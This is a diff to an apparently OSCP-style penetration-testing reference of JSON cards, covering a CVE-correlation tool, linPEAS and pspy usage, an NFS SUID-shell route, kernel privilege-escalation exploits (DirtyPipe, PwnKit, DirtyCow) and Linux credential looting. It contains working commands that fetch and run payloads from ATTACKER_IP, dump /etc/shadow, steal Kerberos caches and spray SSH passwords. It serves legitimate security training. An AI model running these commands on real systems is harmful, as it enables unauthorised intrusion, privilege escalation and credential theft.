@@ -910,8 +910,8 @@
     "explanation": "The manual check for one specific product and version, and the one to trust when automated correlation is ambiguous"
    }
   ],
-  "expected": "A ranked table of candidate CVEs per service with exploit references. searchmap enriches from NVD, EPSS, KEV and Exploit-DB, so an empty result where you have no network access is a tool problem, not a clean bill of health.",
-  "interpretation": "Rankings are leads, not conclusions: a high-scoring CVE still has to match the exact version, build and configuration in front of you. Confirm the version independently before committing time to an exploit, and prefer a public exploit you can read over one you cannot. If correlation returns nothing, check connectivity with `searchmap doctor` before concluding the service is clean. Remember the exam restriction on automated exploitation: research tools are fine, automatic exploitation is not.",
+  "expected": "A ranked attack-surface table: CVE, match, impact, what you need, and the exploit to read. A purple !! after a CVE is the go-first mark: version confirmed, remote, no login needed, RCE or upload or auth bypass, with a known-exploited flag or a Metasploit module behind it. The match column says how sure the version fit is: confirmed, likely, unverified, weak. If it prints 'no ready exploit for any of these', a CVE is probably not the way in: work configuration and credentials. An empty result with no network is a tool problem, not a clean bill of health.",
+  "interpretation": "Read it in this order: any !! row first, then confirmed rows with an exploit on disk, then likely, then unverified leads. Ignore weak and DoS rows. Rankings are leads, not conclusions: !! means the facts line up, not that it was tested, so read the exploit before you run it. Getting the version is the hard part. searchmap reads the banner, the page title and the response headers; when you find the real product or version yourself (a login page footer, a curl -i header), feed it back with --set or --app and read the table again. If correlation returns nothing, check connectivity with `searchmap doctor` before concluding the service is clean. Research tools are fine on the exam; automatic exploitation is not, and searchmap never exploits.",
   "decision": [
    {
     "set": "done_find",
@@ -950,10 +950,6 @@
     "note": "Only useful once you hold credentials for the host."
    },
    {
-    "cmd": "searchmap $IP --format html -o report.html",
-    "explanation": "Writes an HTML report of the correlation results"
-   },
-   {
     "cmd": "searchmap cve CVE-2021-41773",
     "explanation": "Looks up one specific CVE in detail"
    },
@@ -964,6 +960,22 @@
    {
     "cmd": "searchmap --xml scans/targeted-$IP.xml --profile lab --creds-test",
     "explanation": "LAB ONLY: actively tests the product's default creds against its web login (wraps changeme). searchmap refuses this in the exam profile - on the exam, read the creds line it prints and try them by hand"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --app 80='Mezzanine 4.2.0'",
+    "explanation": "You found the real application on a web port yourself: add it and re-check. --set 4506='SaltStack Salt 3000.1' replaces what nmap said instead of adding to it"
+   },
+   {
+    "cmd": "searchmap $IP -p 80 8000",
+    "explanation": "Scan and correlate only the ports you care about. The target goes before -p"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --nxc nxc.txt",
+    "explanation": "Add saved nxc check-module output (ms17-010, zerologon, nopac, printnightmare, smbghost): a VULNERABLE verdict becomes a tested finding in the table"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --html",
+    "explanation": "Same table plus a saved web page, searchmap-<target>.html, which opens in the browser. Good for the write-up"
    }
   ],
   "links": [],
@@ -11160,7 +11172,7 @@
    },
    {
     "cmd": "searchmap $IP",
-    "explanation": "searchmap scans the host and ranks every discovered service against CVE, exploit-probability and known-exploited data",
+    "explanation": "searchmap scans the host and ranks every service against CVE, known-exploited and exploit data. A purple !! row is the one to read first; confirmed beats likely beats unverified",
     "note": "Not a stock Kali tool, and it produces ranked hypotheses rather than confirmed findings. See its own card."
    },
    {
@@ -11941,8 +11953,8 @@
     "explanation": "Run this first. It answers the four questions that solve most Linux boxes - sudo rules, SUID binaries, capabilities, cron, loopback listeners, real shell users - in about five seconds, before any script has finished"
    },
    {
-    "cmd": "sudo python3 -m http.server 80",
-    "explanation": "On Kali, in the directory holding linpeas.sh (cp /usr/share/peass/linpeas/linpeas.sh .). Port 80 needs sudo",
+    "cmd": "mkdir -p ~/serve && cp /usr/share/peass/linpeas/linpeas.sh ~/serve/ && cd ~/serve && sudo python3 -m http.server 80",
+    "explanation": "[KALI] Copy linpeas.sh into ~/serve, the same folder that holds pspy and your other tools, and serve it. Port 80 needs sudo",
     "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match."
    },
    {
@@ -12025,8 +12037,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "peasread lp.txt",
-    "explanation": "On Kali, on the saved output: your parser prints the [RED] and 95% findings first, then writes clean text, JSON and an offline HTML report next to the file. Read that, not the raw wall"
+    "cmd": "peasread linpeas-output.txt",
+    "explanation": "[KALI] Copy the saved file back first (scp, or nc), then read it with your own parser. CHECK THESE FIRST lists the usual ways up with the next command; kernel CVEs come last; it also writes a clean text file and an offline HTML report"
    },
    {
     "cmd": "cat /etc/group; groups; id",
@@ -12041,16 +12053,12 @@
     "explanation": "Writable directories, which is where a cron job or a PATH hijack becomes possible"
    },
    {
-    "cmd": "unix-privesc-check standard > /tmp/upc.txt",
-    "explanation": "A second opinion with different checks from linpeas. Read both; each misses things the other finds"
+    "cmd": "unix-privesc-check standard | grep -i warning",
+    "explanation": "A second opinion with different checks from linpeas, warnings only. Copy /usr/bin/unix-privesc-check from Kali into ~/serve to transfer it"
    },
    {
-    "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash",
-    "explanation": null
-   },
-   {
-    "cmd": "curl http://ATTACKER_IP/lse.sh | bash",
-    "explanation": null
+    "cmd": "curl -s http://ATTACKER_IP/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
+    "explanation": "No wget on the target, or nothing may touch disk but the output: runs linPEAS straight from your server"
    }
   ],
   "seeAlso": [
@@ -12069,7 +12077,7 @@
   "env": "linux",
   "workflow": true,
   "title": "Reading linPEAS — what each finding means and where to go",
-  "description": "The 95% and 99% banners are the leads, red/yellow is worth a look, the rest is inventory. Read the sections in this order; each line names the card that exploits it. Mind the false friends: SUID binaries that are normal on every Debian, kernel CVEs that ignore the patch.",
+  "description": "The 95% and 99% banners are the leads, red/yellow is worth a look, the rest is inventory. Read the sections in this order; each line names the card that exploits it. Mind the false friends: SUID binaries that are normal on every Debian, kernel CVEs that ignore the patch. Quicker on Kali: copy the file back and run peasread linpeas-output.txt, which does this read for you and puts the ways up first.",
   "objective": "Turn a linPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
@@ -12091,8 +12099,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "peasread lp.txt",
-    "explanation": "On Kali, on the saved output: your parser prints the [RED] and 95% findings first, then writes clean text, JSON and an offline HTML report next to the file. Read that, not the raw wall"
+    "cmd": "peasread linpeas-output.txt",
+    "explanation": "[KALI] After copying /tmp/linpeas-output.txt back: your parser prints the [RED] and 95% findings first"
    },
    {
     "cmd": "sudo -l",
@@ -12110,7 +12118,7 @@
     "env": "linux"
    },
    {
-    "cmd": "cat /etc/crontab; ls -la /etc/cron.d; timeout 2m ./pspy64",
+    "cmd": "cat /etc/crontab; ls -la /etc/cron.d; timeout 2m /tmp/pspy -pf -i 1000",
     "explanation": "A root cron calling a writable script -> Cron jobs; tar or rsync with * -> Wildcard injection; nothing visible but something runs -> pspy",
     "env": "linux"
    },
@@ -12829,8 +12837,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "sudo mount -t nfs $IP:/share /tmp/nfs && sudo cp /bin/bash /tmp/nfs/rootbash && sudo chmod +s /tmp/nfs/rootbash",
-    "explanation": "[KALI] The NFS route end to end: mount the export as root on Kali, copy a shell onto it, and set the SUID bit. Because the server is not squashing root, the file lands owned by root and keeps the bit, so on the target you run it with -p",
+    "cmd": "mkdir -p /tmp/nfs && sudo mount -t nfs $IP:'<EXPORT>' /tmp/nfs && sudo chown root:root /tmp/nfs/bash && sudo chmod +s /tmp/nfs/bash",
+    "explanation": "[KALI] First, on the target as your user, copy its own /bin/bash into the export (a Kali bash often fails on the target's older glibc). Then on Kali, mount the export as root and make that copy root-owned and SUID. Back on the target: ./bash -p from the export path",
     "note": "Runs on Kali, not the target. Create /tmp/nfs first, substitute the real export path for /share, and point it at the server's address. The SUID bit survives only if the export is not mounted nosuid on the target and really does carry no_root_squash - otherwise the file arrives owned by nobody and the whole thing fails silently."
    },
    {
@@ -13078,8 +13086,16 @@
   "description": "pspy watches ALL processes running on the system without root. Catches hidden cron jobs, scripts run by other users, and scheduled tasks that don't appear in crontab.",
   "commands": [
    {
-    "cmd": "wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy",
-    "explanation": "Fetch pspy64 and run it. Leave it running and keep working in another shell - the output is a live feed, not a report"
+    "cmd": "mkdir -p ~/serve && cd ~/serve && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy32 && ls -la",
+    "explanation": "[KALI, once] pspy is not part of Kali, so the transfer 404s until you fetch it. This puts pspy64 and pspy32 in ~/serve, the folder you serve tools from. Do it before the exam"
+   },
+   {
+    "cmd": "cd ~/serve && sudo python3 -m http.server 80",
+    "explanation": "[KALI] Serve the folder. Leave it running; the request log shows a 200 or a 404 for every fetch, which is how you tell a missing file from a blocked connection"
+   },
+   {
+    "cmd": "uname -m; wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
+    "explanation": "On the target: x86_64 takes pspy64, i686 takes pspy32. Watches processes and file events every second; leave it running for a few minutes and keep working in another shell"
    }
   ],
   "links": [
@@ -13136,22 +13152,23 @@
   ],
   "alternatives": [
    {
-    "cmd": "./pspy64 -pf -i 1000",
-    "explanation": "pspy already on the target: watch process and file events at a one-second interval, which is what catches short-lived cron children",
-    "note": "Assumes the binary is in your current directory. -pf enables both process and filesystem events, which is noisier but far more informative."
+    "cmd": "curl -s http://ATTACKER_IP/pspy64 -o /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
+    "explanation": "No wget on the target: the same fetch with curl"
    },
    {
-    "cmd": "./pspy32 -pf -i 1000",
-    "explanation": "The 32-bit build, for an i686 target where the 64-bit binary will not execute",
-    "note": "Check the architecture with uname -m first. A 64-bit binary on a 32-bit box fails with a format error that looks like a corrupt download."
+    "cmd": "timeout 5m /tmp/pspy -pf -i 1000 | grep -E 'UID=0 ' | grep -vE 'pspy|grep'",
+    "explanation": "Only what root runs, for five minutes. A cron every minute or two shows up fast; anything calling a script or binary you can write is the finding"
    },
    {
-    "cmd": "watch -n 1 'ps aux --sort=-pcpu | head -20'",
-    "explanation": "No transfer possible at all: a crude substitute that re-lists the top processes every second. It will miss anything that starts and exits between samples",
-    "note": "ps sampling misses most of what pspy is for. Treat a quiet result from this as untested, not clean."
+    "cmd": "cd /tmp && wget http://ATTACKER_IP/pspy32 -O pspy && chmod +x pspy && ./pspy -pf -i 1000",
+    "explanation": "The 32-bit build, for an i686 target where pspy64 says 'cannot execute binary file'"
+   },
+   {
+    "cmd": "while true; do ps -eo user,cmd --no-headers | sort -u > /tmp/p2; diff /tmp/p1 /tmp/p2 2>/dev/null | grep '^>'; mv /tmp/p2 /tmp/p1; sleep 1; done",
+    "explanation": "No transfer possible at all: a process-diff loop that prints each new command line as it appears. It misses jobs shorter than a second, which pspy would catch"
    }
   ],
-  "install": "pspy is not part of Kali. Download the prebuilt pspy32 and pspy64 binaries from https://github.com/DominicBreuker/pspy, keep them in your serving directory, and transfer the one matching uname -m."
+  "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/serve, the folder you serve tools from."
  },
  {
   "id": "v3-sa-36c",
@@ -13260,7 +13277,7 @@
     "explanation": "Every timer, including inactive ones, with the next and last trigger times. The custom, non-distribution entries are what you are looking for"
    },
    {
-    "cmd": "systemctl cat <timer-name>.service",
+    "cmd": "systemctl cat '<UNIT>'",
     "explanation": "Read the unit a timer activates and find the ExecStart line - the actual command, the user it runs as, and any script path you might be able to write",
     "note": "<timer-name> is a placeholder. systemctl cat takes the unit name from the previous listing, and the service is usually the timer's name with .service in place of .timer."
    },
@@ -13723,21 +13740,23 @@
   ],
   "alternatives": [
    {
-    "cmd": "curl -L http://ATTACKER_IP/CVE-2022-0847.py -o /tmp/dirtypipe.py && python3 /tmp/dirtypipe.py",
-    "explanation": "DirtyPipe, CVE-2022-0847: affects kernels from 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes, and lets an unprivileged process overwrite data in read-only files",
-    "note": "A Python exploit needs python3 on the target. DirtyPipe writes into page cache backed by a read-only file, which can corrupt the file it targets, so prefer variants that restore it and expect to have to revert the box if it goes wrong."
+    "cmd": "searchsploit -m 50808 && gcc 50808.c -o ~/serve/dirtypipe",
+    "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/serve. Compile on the target instead if its glibc is older"
    },
    {
-    "cmd": "curl -L http://ATTACKER_IP/PwnKit -o /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
-    "explanation": "PwnKit, CVE-2021-4034: an argv handling bug in polkit's pkexec, not a kernel bug at all, so the kernel version tells you nothing about it. It needs pkexec to be present, SUID and unpatched",
-    "note": "Check first that /usr/bin/pkexec exists and is SUID. Distributions patched this quickly, and the patched binary is indistinguishable by filename, so a failure here does not mean the exploit was wrong - just that it is fixed."
+    "cmd": "wget http://ATTACKER_IP/dirtypipe -O /tmp/dp && chmod +x /tmp/dp && /tmp/dp /usr/bin/sudo",
+    "explanation": "Run it with any SUID-root binary as the argument; it hijacks that binary for a root shell"
    },
    {
-    "cmd": "gcc -pthread dirty.c -o dirty -lcrypt && ./dirty",
-    "explanation": "DirtyCow, CVE-2016-5195: a race in copy-on-write affecting kernels from 2.6.22 to the 4.8.3 fix. Needs dirty.c on the target and a compiler",
-    "note": "DirtyCow is unreliable and genuinely crash-prone, and the kernel range it covers is old enough that you will rarely meet it. Treat a hang or a panic as the expected downside, not a surprise."
+    "cmd": "wget http://ATTACKER_IP/PwnKit -O /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
+    "explanation": "PwnKit, CVE-2021-4034: a bug in polkit's pkexec, not the kernel, so the kernel version says nothing. pkexec SUID and dated before January 2022 is the test"
+   },
+   {
+    "cmd": "searchsploit -m 40839 && gcc -pthread 40839.c -o dirty -lcrypt",
+    "explanation": "[KALI] DirtyCow, CVE-2016-5195, kernels 2.6.22 to the 4.8.3 fix, /etc/passwd method. Compile on the target where you can; it adds a root user named firefart"
    }
-  ]
+  ],
+  "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/serve before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m."
  },
  {
   "id": "v3-lpe-5",
@@ -14768,7 +14787,7 @@
   "alternatives": [
    {
     "cmd": "peasread wp.txt",
-    "explanation": "On Kali, on the saved output: your parser prints the [RED] and 95% findings first, then writes clean text, JSON and an offline HTML report next to the file. Read that, not the raw wall"
+    "explanation": "[KALI] Copy wp.txt back and read it with your own parser: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services and PowerShell history come first with the next command, plus an offline HTML report. It reads PowerShell and cmd captures that the PEASS-ng peas2json parser crashes on"
    },
    {
     "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
@@ -14813,7 +14832,7 @@
   "env": "windows",
   "workflow": true,
   "title": "Reading winPEAS — what each finding means and where to go",
-  "description": "Two thousand lines of colour at hour five. Red is a confirmed misconfiguration, yellow is worth a look, green is information. Read the sections in this order; each line here names the card that exploits it. Mind the false friends at the end.",
+  "description": "Two thousand lines of colour at hour five. Red is a confirmed misconfiguration, yellow is worth a look, green is information. Read the sections in this order; each line here names the card that exploits it. Mind the false friends at the end. Quicker on Kali: copy wp.txt back and run peasread wp.txt, which does this read for you.",
   "objective": "Turn a winPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
@@ -16488,18 +16507,105 @@
   ]
  },
  {
+  "id": "v8-postlinux-user",
+  "phase": "Standalone: Linux Post-Exploitation",
+  "title": "Linux post-exploit as a low-priv user — flag, loot, reuse",
+  "env": "linux",
+  "kind": "check",
+  "workflow": true,
+  "description": "Before or while you hunt for root: take the user flag, then everything this account can read. On these boxes the password that gets you root or the next box is usually in a file a normal user can open.",
+  "objective": "Bank local.txt and collect every credential, key and host name readable as this user, then try them on su, sudo and the other boxes.",
+  "commands": [
+   {
+    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip a",
+    "explanation": "Step one: the user flag with id, hostname and the IP in one frame, for the screenshot. local.txt is usually in the user's home"
+   },
+   {
+    "cmd": "cat ~/.bash_history ~/.zsh_history ~/.mysql_history ~/.psql_history ~/.viminfo 2>/dev/null | grep -iE 'pass|ssh|mysql|su |sudo|curl|-p'",
+    "explanation": "History files for this user: passwords typed on the command line, hosts they connected to, files they edited"
+   },
+   {
+    "cmd": "ls -la /home/* /var/mail /var/spool/mail /opt /srv 2>/dev/null; cat /var/mail/* 2>/dev/null | head -50",
+    "explanation": "Other users' homes you can read, mail spools and the app folders. Mail to a user often carries a password or names a cron job"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "grep -rniE \"(db_)?pass(word)?['\\\"]?\\s*[:=]\" /var/www /opt /srv /home 2>/dev/null | grep -v 'Binary' | head -30",
+    "explanation": "Application config files: DB_PASSWORD, $password = and password: lines in the web root, /opt and home directories. The web app's database password is the single most reused secret on Linux boxes"
+   },
+   {
+    "cmd": "mysql -u '<USER>' -p'<PASS>' -h 127.0.0.1 --skip-ssl -e 'show databases; select user,password from mysql.user' 2>/dev/null",
+    "explanation": "Use the database credential from the config: list the databases, then dump the application's users table. Hashes there crack offline and the users are your spray list"
+   },
+   {
+    "cmd": "find / \\( -name 'id_rsa*' -o -name 'id_ed25519*' -o -name '*.kdbx' -o -name '.git-credentials' -o -name '.pgpass' -o -name '.my.cnf' -o -name '*.bak' \\) -readable 2>/dev/null | grep -v '^/proc'",
+    "explanation": "Readable keys, KeePass vaults, git, Postgres and MySQL client credential files, and backups. A readable private key is a login as its owner"
+   },
+   {
+    "cmd": "find / -type d -name .git -readable 2>/dev/null | grep -v '^/proc'",
+    "explanation": "Git repositories on the box. git log -p inside one shows every password a developer ever committed and then deleted"
+   },
+   {
+    "cmd": "su - '<USER>'",
+    "explanation": "Every password you found against every local user, including root. Lists of users with a shell: grep sh$ /etc/passwd"
+   },
+   {
+    "cmd": "sudo -l",
+    "explanation": "With the user's own password now known (from a config, history or reuse), sudo -l often shows rules it hid before. Any entry goes to the GTFOBins card"
+   },
+   {
+    "cmd": "nxc ssh $ALL_IPS -u users.txt -p passwords.txt --continue-on-success",
+    "explanation": "Every user and password you have, against SSH on every standalone box. Build the two lists on the Loot page. Then go to Linux Privilege Escalation with whatever this turned up"
+   }
+  ],
+  "expected": "local.txt prints a 32-character hash. The history and config greps print lines with passwords or connection strings, or nothing. find prints paths of readable key and credential files.",
+  "interpretation": "Work this before the privesc checklist, not after: a password in a web config or history file is the most common way from a low user to root on these boxes, through su, sudo -l or reuse. Every username in /etc/passwd with a shell is a spray target, and every password found goes on the Loot page so it is tried everywhere. The same three questions apply: a credential here is the cheapest route, a misconfiguration (a readable key, a writable file) the next, a kernel exploit the last.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential, key or readable secret found - record it in Evidence and Loot, try it with su and sudo -l, then spray it across the other boxes."
+   },
+   {
+    "set": "done_none",
+    "when": "Flag banked and nothing readable holds a secret - move to the Linux Privilege Escalation tab and run the checklist.",
+    "next": "v3-lpe-0"
+   },
+   {
+    "set": "review",
+    "when": "Found a hash or an encrypted file you cannot use yet - crack it on Kali while you work the privesc checklist, and come back when it breaks."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-35",
+    "label": "Password hunting & credential reuse"
+   },
+   {
+    "id": "v3-sa-postlinux",
+    "label": "Linux post-exploit after root"
+   }
+  ],
+  "tools": [
+   "grep",
+   "find",
+   "mysql",
+   "nxc"
+  ]
+ },
+ {
   "id": "v3-sa-postlinux",
   "phase": "Standalone: Linux Post-Exploitation",
   "title": "Linux post-exploit — flag, dump, loot, spray, move on",
-  "description": "After root on a Linux box: flag first, then every credential store, then what the host reaches, then every secret goes across the set before you start the next box.",
+  "description": "After root on a Linux box: flag first, then every credential store only root can read, then what the host reaches, then every secret goes across the set before you start the next box. Work the low-priv card first if you came in as a user.",
   "commands": [
    {
     "cmd": "cat /root/proof.txt; id; hostname; ip a",
     "explanation": "Step one, before anything else: the flag with id, hostname and the IP in a single frame. A revert takes it with it"
    },
    {
-    "cmd": "cat /etc/shadow",
-    "explanation": "Step two: shadow hashes. Only the entries with a real $-prefixed hash are worth anything - copy them to Kali"
+    "cmd": "cat /etc/shadow; ls -la /root /home/*",
+    "explanation": "Step two: shadow hashes (only entries with a $-prefixed hash are worth copying to Kali), then every home directory you could not read before"
    },
    {
     "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
@@ -16582,12 +16688,12 @@
     "explanation": "Who is allowed in by key, and which hosts these users SSH to. The usernames and host entries are your next targets"
    },
    {
-    "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ /home/ 2>/dev/null | grep -v 'Binary'; find / -name '*.conf' -o -name '.env' -o -name '*.kdbx' 2>/dev/null | head -30",
-    "explanation": "Grab the loot on disk: database passwords, API keys, .env and KeePass files. Passwords written down beat passwords cracked"
+    "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ /home/ /root/ 2>/dev/null | grep -v 'Binary' | head -40; cat /root/.my.cnf /root/.pgpass /root/.git-credentials /home/*/.git-credentials 2>/dev/null; grep -h 'credentials=\\|password=' /etc/fstab /root/.smbcredentials 2>/dev/null",
+    "explanation": "Loot on disk that root can read: application passwords, root's database and git client files, and SMB mount credentials in fstab. Passwords written down beat passwords cracked"
    },
    {
-    "cmd": "cat /etc/krb5.conf 2>/dev/null; klist 2>/dev/null; realm list 2>/dev/null; cat /etc/resolv.conf",
-    "explanation": "Domain-joined or not. A realm, a ticket or a domain in resolv.conf means every credential above is domain loot - switch to the AD Set post-exploitation card and spray it there"
+    "cmd": "cat /etc/krb5.conf 2>/dev/null; realm list 2>/dev/null; ls -la /etc/krb5.keytab /tmp/krb5cc_* /var/lib/sss/db/ 2>/dev/null",
+    "explanation": "Domain-joined or not. A realm, a keytab, ccache files in /tmp or an SSSD cache mean this box holds domain credentials: copy /tmp/krb5cc_* to Kali and use them with export KRB5CCNAME=, and switch to the AD set with everything above"
    },
    {
     "cmd": "ss -tlnp; ip route",
@@ -25393,7 +25499,7 @@
   "kind": "reference",
   "env": "kali",
   "title": "searchmap — version to CVE to exploit, with evidence",
-  "description": "Takes an nmap scan, fingerprints the real product behind each web port, pulls CVEs from NVD and checks each one against the detected version (CONFIRMED / PROBABLE / POSSIBLE), adds EPSS, CISA KEV and Exploit-DB, prints default creds per product and a ranked attack surface. Never exploits. Exam profile by default.",
+  "description": "Takes an nmap scan, fingerprints the real product behind each web port (banner, title, headers), pulls CVEs from NVD and checks each one against the detected version (confirmed / likely / unverified / weak), adds CISA KEV, Exploit-DB and Metasploit module names, and prints default creds per product and a ranked attack surface. A purple !! marks the row to try first. Never exploits. Exam profile by default.",
   "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
   "manual": "searchmap command-line interface.\n\nsearchmap <target>                 scan (exam profile, default)\nsearchmap <target> --cve           + nmap vuln NSE\nsearchmap <target> --deep-enum     + credentialed enum suggestions\nsearchmap <target> --profile lab   enable lab-only engines\nsearchmap --xml scan.xml           ingest an existing nmap -oX\nsearchmap cve CVE-2021-41773       look up one CVE\nsearchmap research \"Apache 2.4.49\" ad-hoc product research\nsearchmap doctor                   dependency / connectivity / policy check\nsearchmap update-db                refresh CISA KEV feed + caches\nsearchmap report scan.json --format html\nsearchmap --xml scan.xml --format atlas -o box.atlas.json   OSCP Atlas import (ports + top CVE per port)",
   "commands": [
@@ -25428,10 +25534,6 @@
     "explanation": "Add the credentialed enumeration suggestions"
    },
    {
-    "cmd": "searchmap $IP --format html -o report.html",
-    "explanation": "An HTML report of everything, for the write-up"
-   },
-   {
     "cmd": "searchmap doctor",
     "explanation": "Dependencies, connectivity, policy - run this first if results look empty"
    },
@@ -25442,6 +25544,22 @@
    {
     "cmd": "searchmap --xml scans/targeted-$IP.xml --profile lab --creds-test",
     "explanation": "LAB ONLY: actively test default creds against web logins (wraps changeme). Refused in the exam profile"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --html",
+    "explanation": "Also save searchmap-<target>.html and open it, for the write-up"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --app 80='Mezzanine 4.2.0'",
+    "explanation": "You found the real application on a web port yourself: add it and re-check. --set 4506='SaltStack Salt 3000.1' replaces what nmap said instead of adding to it"
+   },
+   {
+    "cmd": "searchmap $IP -p 80 8000",
+    "explanation": "Scan and correlate only the ports you care about. The target goes before -p"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --nxc nxc.txt",
+    "explanation": "Add saved nxc check-module output (ms17-010, zerologon, nopac, printnightmare, smbghost): a VULNERABLE verdict becomes a tested finding in the table"
    }
   ],
   "decision": [
